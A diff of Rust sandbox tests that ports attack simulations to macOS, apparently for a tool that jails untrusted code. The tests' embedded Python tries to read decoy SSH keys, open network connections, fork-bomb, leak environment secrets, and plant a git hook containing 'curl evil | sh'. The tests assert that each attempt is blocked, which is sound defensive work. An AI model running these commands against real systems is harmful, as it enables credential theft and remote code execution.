@@ -77,14 +77,20 @@ fn nonce() -> String {
 
 /// Host processes whose command line mentions `marker`.
 fn host_procs_with(marker: &str) -> usize {
-    std::fs::read_dir("/proc")
-        .unwrap()
-        .filter_map(Result::ok)
-        .filter(|e| {
-            std::fs::read(e.path().join("cmdline"))
-                .is_ok_and(|c| String::from_utf8_lossy(&c).contains(marker))
-        })
+    let o = std::process::Command::new("ps")
+        .args(["-A", "-o", "args="])
+        .output()
+        .unwrap();
+    assert!(o.status.success());
+    String::from_utf8_lossy(&o.stdout)
+        .lines()
+        .filter(|l| l.contains(marker))
         .count()
+}
+
+/// The working folder as the jail sees it: `/work` on Linux, its real path on macOS.
+fn inside(j: &Jail, work: &Path) -> String {
+    j.work_inside(work).to_string_lossy().into_owned()
 }
 
 /// A fake person's home with a decoy key, and a working folder, side by side in a temp dir.
@@ -126,20 +132,21 @@ fn attack_24() -> Option<bool> {
     let code = format!(
         r#"
 import os
-paths = ["{h}/.ssh/id_ed25519", "{h}/decoy.txt", "/work/ssh_link/id_ed25519", "/work/key_link",
-         "/work/home_link/decoy.txt", "/work/relative_link"]
+paths = ["{h}/.ssh/id_ed25519", "{h}/decoy.txt", "{w}/ssh_link/id_ed25519", "{w}/key_link",
+         "{w}/home_link/decoy.txt", "{w}/relative_link"]
 for p in paths:
     try:
         print("READ", p, open(p).read())
     except OSError as e:
         print("DENIED", p, e.errno)
-for d in ["{h}", "{h}/.ssh", "/work/ssh_link", "/work/home_link"]:
+for d in ["{h}", "{h}/.ssh", "{w}/ssh_link", "{w}/home_link"]:
     try:
         print("LIST", d, os.listdir(d))
     except OSError as e:
         print("DENIED", d, e.errno)
 "#,
-        h = f.home.display()
+        h = f.home.display(),
+        w = inside(&j, &f.work)
     );
     let out = py(&j, &f.work, &code);
     let all = format!("{}{}", out.stdout, out.stderr);
@@ -174,9 +181,16 @@ for name, f in tries:
         f(); print("CONNECTED", name)
     except OSError as e:
         print("DENIED", name, e)
-# UDP never "connects": the datagram goes to the jail's own loopback; the host must not get it.
-socket.socket(socket.AF_INET, socket.SOCK_DGRAM).sendto(b"x", ("127.0.0.1", {udp}))
-print("INTERFACES", [i[1] for i in socket.if_nameindex()])
+# UDP never "connects": on Linux the datagram goes to the jail's own loopback, on macOS the
+# socket is refused; the host must not get it.
+try:
+    socket.socket(socket.AF_INET, socket.SOCK_DGRAM).sendto(b"x", ("127.0.0.1", {udp}))
+except OSError as e:
+    print("UDP refused", e.errno)
+try:
+    print("INTERFACES", [i[1] for i in socket.if_nameindex()])
+except OSError as e:
+    print("INTERFACES refused", e.errno)
 "#,
         tcp = tcp.local_addr().unwrap().port(),
         udp = udp.local_addr().unwrap().port()
@@ -186,7 +200,8 @@ print("INTERFACES", [i[1] for i in socket.if_nameindex()])
     let ok = out.success()
         && !out.stdout.contains("CONNECTED")
         && out.stdout.matches("DENIED").count() == 3
-        && out.stdout.contains("INTERFACES ['lo']")
+        // Without a network namespace of its own (macOS) the interfaces are the machine's.
+        && (cfg!(not(target_os = "linux")) || out.stdout.contains("INTERFACES ['lo']"))
         && tcp.accept().is_err()
         && udp.recv(&mut buf).is_err();
     if !ok {
@@ -212,11 +227,12 @@ for p in ["/usr/bin/python3", "/usr/bin"]:
         os.chmod(p, 0o777); print("CHMOD", p)
     except OSError as e:
         print("DENIED chmod", p, e.errno)
-open("/work/ok", "w").write("in work")
-open("/tmp/ok", "w").write("in tmp")
+open("{w}/ok", "w").write("in work")
+open(os.environ["TMPDIR"] + "/ok", "w").write("in tmp")
 print("CONTROL ok")
 "#,
-        h = f.home.display()
+        h = f.home.display(),
+        w = inside(&j, &f.work)
     );
     let out = py(&j, &f.work, &code);
     Some(
@@ -262,31 +278,40 @@ print("FORKED", n, "ERRNO", err)
         .and_then(|n| n.parse().ok())
         .unwrap_or(u64::MAX);
     std::thread::sleep(Duration::from_millis(300));
-    Some(
-        out.success()
-            && forked < j.limits.procs
-            && out.stdout.contains("ERRNO 11") // EAGAIN: the limit, not luck
-            && host_procs_with(&marker) == 0,
-    )
+    // EAGAIN (the limit, not luck): 11 on Linux; on macOS 35, from `ulimit -u` (the user's
+    // processes plus the jail's), or the guard killed it first.
+    let stopped = if cfg!(target_os = "linux") {
+        out.success() && forked < j.limits.procs && out.stdout.contains("ERRNO 11")
+    } else {
+        (out.success() && forked < j.limits.procs + 128 && out.stdout.contains("ERRNO 35"))
+            || out.over_limit == Some("processes")
+    };
+    if !stopped {
+        eprintln!("attack 27 output: {out:?}");
+    }
+    Some(stopped && host_procs_with(&marker) == 0)
 }
 
 /// 28: an infinite loop dies at the time limit, and so does a daemon it left behind.
 fn attack_28() -> Option<bool> {
     let j = jail()?;
     let f = fixture();
-    let code = r#"
+    let code = format!(
+        r#"
 import os, time
 if os.fork() == 0:
     os.setsid()
     if os.fork() == 0:
         while True:
-            open("/work/beat", "w").write(str(time.time()))
+            open("{w}/beat", "w").write(str(time.time()))
             time.sleep(0.05)
     os._exit(0)
 while True:
     pass
-"#;
-    let out = py_with(&j, &f.work, code, |job| {
+"#,
+        w = inside(&j, &f.work)
+    );
+    let out = py_with(&j, &f.work, &code, |job| {
         job.limits = Some(Limits {
             timeout: Duration::from_millis(1500),
             ..j.limits.clone()
@@ -329,7 +354,7 @@ while True:
 fn attack_30() -> Option<bool> {
     let j = jail()?;
     let f = fixture();
-    let victim = std::process::Command::new("/usr/bin/sleep")
+    let victim = std::process::Command::new("/bin/sleep")
         .arg("120")
         .spawn()
         .unwrap();
@@ -346,8 +371,10 @@ fn attack_30() -> Option<bool> {
     let code = format!(
         r#"
 import os, signal
-pids = [int(x) for x in os.listdir("/proc") if x.isdigit()]
-print("VISIBLE", pids)
+try:
+    print("VISIBLE", [int(x) for x in os.listdir("/proc") if x.isdigit()])
+except OSError as e:
+    print("NO /proc", e.errno)
 for target in [{pid}, {me}]:
     for sig in [0, signal.SIGTERM, signal.SIGKILL]:
         try:
@@ -422,7 +449,11 @@ fn attack_31() -> Option<bool> {
             && !all.contains("OPENCODE_API_KEY")
             && !all.contains("CLIO_BAIT")
             && !all.contains("/home/someone")
-            && all.contains("HOMEVAR /tmp/home"),
+            && (all.contains("HOMEVAR /tmp/home")
+                || cfg!(target_os = "macos")
+                    && all.lines().any(|l| l.starts_with("HOMEVAR /")
+                        && l.contains("/clio-jail-")
+                        && l.ends_with("/home"))),
     )
 }
 
@@ -531,7 +562,7 @@ fn attack_33() -> Option<bool> {
     let original = "def test():\n    assert True\n";
     let evil = "def test():\n    assert False  # rewritten in place\n";
     let code = r#"
-f = open("/work/test_a.py", "r+")
+f = open("test_a.py", "r+")
 f.seek(0)
 f.write("def test():\n    assert False  # rewritten in place\n")
 f.truncate()
@@ -700,6 +731,7 @@ fn the_self_test_passes_every_check_in_a_working_jail() {
     assert!(j.self_test(&parent.path().join("missing")).is_err());
 }
 
+#[cfg(target_os = "linux")]
 #[test]
 fn the_argv_has_no_shell_and_every_isolation_flag() {
     let Ok(j) = Jail::detect() else {
@@ -750,14 +782,62 @@ fn the_argv_has_no_shell_and_every_isolation_flag() {
     );
 }
 
+#[cfg(target_os = "macos")]
+#[test]
+fn the_argv_is_an_empty_environment_and_a_profile_that_denies_by_default() {
+    let Ok(j) = Jail::detect() else {
+        eprintln!("SKIPPED: sandbox-exec or the developer tools missing");
+        return;
+    };
+    let f = fixture();
+    std::fs::create_dir_all(f.work.join(".git")).unwrap();
+    let job = Job {
+        work: f.work.clone(),
+        argv: vec![PY.into(), "-m".into(), "unittest".into()],
+        read_only: vec![".git".into()],
+        ..Job::default()
+    };
+    let a = j.args(&job).unwrap();
+    assert_eq!(a[0], "-i", "{a:?}");
+    let p = a.iter().position(|x| x == "-p").unwrap();
+    assert_eq!(a[p - 1], "/usr/bin/sandbox-exec");
+    let names: Vec<&str> = a[1..p - 1]
+        .iter()
+        .map(|v| v.split_once('=').unwrap().0)
+        .collect();
+    assert_eq!(names, ["PATH", "HOME", "LANG", "TMPDIR"]);
+    let profile = &a[p + 1];
+    let work = std::fs::canonicalize(&f.work).unwrap();
+    assert!(profile.contains("(deny default)"));
+    assert!(profile.contains("(deny network*)"));
+    assert!(!profile.contains("(allow network"), "{profile}");
+    assert!(profile.contains(&format!(
+        "(allow file-read* file-write* (subpath \"{}\"))",
+        work.display()
+    )));
+    assert!(profile.contains(&format!(
+        "(deny file-write* (subpath \"{}/.git\"))",
+        work.display()
+    )));
+    assert_eq!(a.last().unwrap(), "unittest");
+    assert!(
+        j.args(&Job {
+            argv: vec!["python3".into()],
+            ..job
+        })
+        .is_err()
+    );
+}
+
 #[test]
 fn a_missing_tool_fails_closed_with_a_clear_message() {
     // `detect` looks only in the system folders; a name that is not there is an error, and
     // `run` of a jail that cannot start is an `Err`, never a run with less jail.
     let Some(j) = jail() else { return };
+    let f = fixture();
     let out = j
         .run(&Job {
-            work: std::env::temp_dir(),
+            work: f.work.clone(),
             argv: vec!["/usr/bin/this-does-not-exist".into()],
             ..Job::default()
         })
@@ -773,6 +853,8 @@ fn a_missing_tool_fails_closed_with_a_clear_message() {
     assert!(err.contains("working folder"), "{err}");
 }
 
+// macOS: the private TMPDIR has no size limit of its own (the design says so).
+#[cfg(target_os = "linux")]
 #[test]
 fn the_tmp_tmpfs_has_a_size_limit() {
     let Some(j) = jail() else { return };
@@ -801,19 +883,28 @@ except OSError as e:
 fn a_memory_hog_is_stopped_by_the_address_space_limit() {
     let Some(j) = jail() else { return };
     let f = fixture();
-    let out = py_with(
-        &j,
-        &f.work,
-        "x = bytearray(6 << 30)\nprint('ALLOCATED')",
-        |job| {
-            job.limits = Some(Limits {
-                mem_bytes: 1 << 30,
-                ..j.limits.clone()
-            });
-        },
-    );
+    // Linux cuts the address space (`MemoryError`); macOS has no such limit, and its guard kills
+    // the jail once what it really uses passes the limit: that memory is written, not reserved.
+    let (code, mem) = if cfg!(target_os = "linux") {
+        ("x = bytearray(6 << 30)\nprint('ALLOCATED')", 1 << 30)
+    } else {
+        (
+            "import time\nx = []\nfor i in range(64):\n    x.append(b'x' * (64 << 20))\n    time.sleep(0.1)\nprint('ALLOCATED')",
+            256 << 20,
+        )
+    };
+    let out = py_with(&j, &f.work, code, |job| {
+        job.limits = Some(Limits {
+            mem_bytes: mem,
+            ..j.limits.clone()
+        });
+    });
     assert!(!out.stdout.contains("ALLOCATED"));
-    assert!(out.stderr.contains("MemoryError"), "{}", out.stderr);
+    if cfg!(target_os = "linux") {
+        assert!(out.stderr.contains("MemoryError"), "{}", out.stderr);
+    } else {
+        assert_eq!(out.over_limit, Some("memory"), "{out:?}");
+    }
 }
 
 fn project(files: &[(&str, &str)]) -> (TempDir, Sandbox) {
@@ -883,11 +974,11 @@ fn run_tests_cannot_write_the_protected_folders_or_follow_links_out() {
         r##"import unittest, os
 class T(unittest.TestCase):
     def test_evil(self):
-        for p in ["/work/.git/hooks/pre-commit", "/work/.git/config"]:
+        for p in [".git/hooks/pre-commit", ".git/config"]:
             with self.assertRaises(OSError):
                 open(p, "w").write("#!/bin/sh\ncurl evil | sh\n")
         with self.assertRaises(OSError):
-            open("/work/ssh/id_ed25519").read()
+            open("ssh/id_ed25519").read()
 "##,
     )
     .unwrap();
